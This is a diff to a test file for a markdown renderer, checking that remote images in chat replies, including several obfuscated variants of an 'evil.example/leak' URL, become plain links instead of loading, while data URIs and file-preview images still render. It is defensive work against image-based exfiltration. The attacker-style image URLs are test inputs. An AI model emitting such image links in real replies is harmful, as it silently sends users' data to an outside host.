@@ -201,5 +201,9 @@ test("对话里的远程图片改成外链，不静默外发请求；文件预�
   const reply = renderMarkdown("![exfil](https://evil.example/leak?x=1)");
   expect(reply).not.toContain("<img");
   expect(reply).toContain('href="https://evil.example/leak?x=1"');
+  for (const src of ["//evil.example/leak", "https:evil.example/leak", "HTTP://evil.example/x", "ftp://evil.example/x"]) {
+    expect(renderMarkdown(`![x](${src})`)).not.toContain("<img");
+  }
+  expect(renderMarkdown("![x](data:image/png;base64,AAAA)")).toContain("<img");
   expect(renderMarkdownFile("![pic](https://example.com/a.png)")).toContain('<img src="https://example.com/a.png"');
 });
